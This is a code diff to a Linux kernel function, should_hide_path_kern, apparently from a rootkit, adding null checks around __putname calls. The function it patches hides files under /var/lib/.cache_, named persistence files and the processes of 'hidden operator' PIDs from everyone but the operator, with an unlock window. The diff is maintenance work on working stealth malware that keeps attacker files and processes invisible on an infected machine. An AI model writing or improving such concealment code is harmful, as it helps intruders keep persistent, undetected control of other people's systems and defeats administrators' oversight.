@@ -303,21 +303,25 @@ notrace bool should_hide_path_kern(const char *kpath)
     }
 
     if (strstr(kpath, "/boot/initrd.img-") != NULL) {
-        __putname(clean);
+        if (clean)
+            __putname(clean);
         return false;
     }
     /* v8.8 (CP-2): same pid-gate as should_hide_path() — only hidden
      * operator processes may access .cache_ files directly. */
     if (strstr(kpath, "/var/lib/.cache_") != NULL) {
         if (is_hidden_pid(current->pid) || is_hidden_pid(current->tgid)) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             return false; /* hidden operator — allow */
         }
         if (nch_unlock_cached_state()) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             return false; /* unlock window — allow (cached: atomic ctx) */
         }
-        __putname(clean);
+        if (clean)
+            __putname(clean);
         return true;     /* everyone else — hide */
     }
     /* v8.10: mirror should_hide_path() explicit persistence name checks.
@@ -331,12 +335,14 @@ notrace bool should_hide_path_kern(const char *kpath)
             (strcmp(kname, nch_paf_3()) == 0 ||
              strcmp(kname, nch_paf_4()) == 0 ||
              strncmp(kname, nch_paf_6(), 12) == 0)) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             return true;
         }
     }
     if (strstr(kpath, "/etc/initramfs/") != NULL) {
-        __putname(clean);
+        if (clean)
+            __putname(clean);
         return false;
     }
 
@@ -344,7 +350,8 @@ notrace bool should_hide_path_kern(const char *kpath)
         const char *bname = strrchr(kpath, '/');
         if (!nch_unlock_cached_state() && bname && bname[1] == '.' &&
             strncmp(bname + 2, "cache_", 6) == 0) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             return true;
         }
     }
@@ -352,7 +359,8 @@ notrace bool should_hide_path_kern(const char *kpath)
     if (!nch_unlock_cached_state()) {
         for (i = 0; nch_patterns[i] != NULL; i++) {
             if (ci_contains(kpath, nch_patterns[i])) {
-                __putname(clean);
+                if (clean)
+                    __putname(clean);
                 return true;
             }
         }
@@ -372,19 +380,22 @@ notrace bool should_hide_path_kern(const char *kpath)
         pid_buf[j] = '\0';
 
         if (kstrtoint(pid_buf, 10, &pid) < 0) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             return false;
         }
 
         if (j > 0 && (is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid))) {
-            __putname(clean);
+            if (clean)
+                __putname(clean);
             if (pid == (int)task_tgid_vnr(current))
                 return false;
             return true;
         }
     }
 
-    __putname(clean);
+    if (clean)
+        __putname(clean);
     return false;
 }
 
